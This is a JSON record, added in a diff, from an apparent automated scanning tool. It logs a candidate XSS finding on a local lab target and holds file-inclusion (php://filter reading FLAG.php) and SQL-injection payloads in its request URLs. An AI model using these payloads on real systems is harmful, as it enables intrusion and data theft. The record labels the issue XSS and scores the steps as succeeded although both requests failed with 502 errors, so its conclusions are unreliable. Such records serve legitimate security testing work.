@@ -1,0 +1,181 @@
+{
+  "candidate_id": "cand-0027-http-127-0-0-1-61320-page-php-3a-2f-2ffilter-2fc",
+  "vuln_class": "XSS",
+  "target": "http://127.0.0.1:61320",
+  "surface": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27",
+  "parameter": "page",
+  "summary": "XSS candidate from http_request: 1",
+  "score": 0.835,
+  "evidence_ids": [
+    "evi-20261018132314-b7e3a3",
+    "evi-20261018132315-57ab72"
+  ],
+  "missing": [],
+  "state": "discovered",
+  "source": "evidence",
+  "support_count": 2,
+  "source_tools": [
+    "http_request"
+  ],
+  "signal_types": [
+    "reflection"
+  ],
+  "deterministic_evidence_score": 0.7,
+  "evidence_slices": [
+    {
+      "evidence_id": "evi-20261018132314-b7e3a3",
+      "tool": "http_request",
+      "target": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27",
+        "path": null,
+        "params": {
+          "page": "1",
+          "q": "SAGE_REFLECT_7x7",
+          "id": "1"
+        },
+        "parameter": null,
+        "location": null,
+        "baseline_value": null,
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27&page=1&q=SAGE_REFLECT_7x7&id=1",
+          "confidence": 0.95
+        },
+        {
+          "type": "http_status",
+          "value": "502",
+          "confidence": 0.95
+        },
+        {
+          "type": "service",
+          "value": "text/plain; charset=utf-8",
+          "confidence": 0.7
+        },
+        {
+          "type": "service",
+          "value": "server:BaseHTTP/0.6 Python/3.11.15",
+          "confidence": 0.72
+        },
+        {
+          "type": "parameter",
+          "value": "page",
+          "confidence": 0.8
+        },
+        {
+          "type": "parameter",
+          "value": "q",
+          "confidence": 0.8
+        },
+        {
+          "type": "parameter",
+          "value": "id",
+          "confidence": 0.8
+        },
+        {
+          "type": "reflection",
+          "value": "1",
+          "confidence": 0.85
+        },
+        {
+          "type": "vuln",
+          "value": "server_error_from_input",
+          "confidence": 0.78
+        }
+      ],
+      "stdout_excerpt": "URL: http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27&page=1&q=SAGE_REFLECT_7x7&id=1 Status: 502 Body: proxy upstream error: [Errno 61] Connection refused",
+      "stderr_excerpt": "",
+      "deterministic_score": 0.7,
+      "score_reasons": [
+        "step succeeded",
+        "vulnerability observation",
+        "marker reflected"
+      ]
+    },
+    {
+      "evidence_id": "evi-20261018132315-57ab72",
+      "tool": "http_request",
+      "target": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27",
+        "path": null,
+        "params": {
+          "page": "1",
+          "q": "sage",
+          "id": "' OR '1'='1"
+        },
+        "parameter": null,
+        "location": null,
+        "baseline_value": null,
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27&page=1&q=sage&id=%27+OR+%271%27%3D%271",
+          "confidence": 0.95
+        },
+        {
+          "type": "http_status",
+          "value": "502",
+          "confidence": 0.95
+        },
+        {
+          "type": "service",
+          "value": "text/plain; charset=utf-8",
+          "confidence": 0.7
+        },
+        {
+          "type": "service",
+          "value": "server:BaseHTTP/0.6 Python/3.11.15",
+          "confidence": 0.72
+        },
+        {
+          "type": "parameter",
+          "value": "page",
+          "confidence": 0.8
+        },
+        {
+          "type": "parameter",
+          "value": "q",
+          "confidence": 0.8
+        },
+        {
+          "type": "parameter",
+          "value": "id",
+          "confidence": 0.8
+        },
+        {
+          "type": "reflection",
+          "value": "1",
+          "confidence": 0.85
+        },
+        {
+          "type": "vuln",
+          "value": "server_error_from_input",
+          "confidence": 0.78
+        }
+      ],
+      "stdout_excerpt": "URL: http://127.0.0.1:61320/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2FFLAG.php&q=%27+OR+%271%27%3D%271&id=1%27&page=1&q=sage&id=%27+OR+%271%27%3D%271 Status: 502 Body: proxy upstream error: [Errno 61] Connection refused",
+      "stderr_excerpt": "",
+      "deterministic_score": 0.7,
+      "score_reasons": [
+        "step succeeded",
+        "vulnerability observation",
+        "marker reflected"
+      ]
+    }
+  ],
+  "baron_task": "Judge whether this candidate is a real issue, a false positive, or needs a specific next probe."
+}
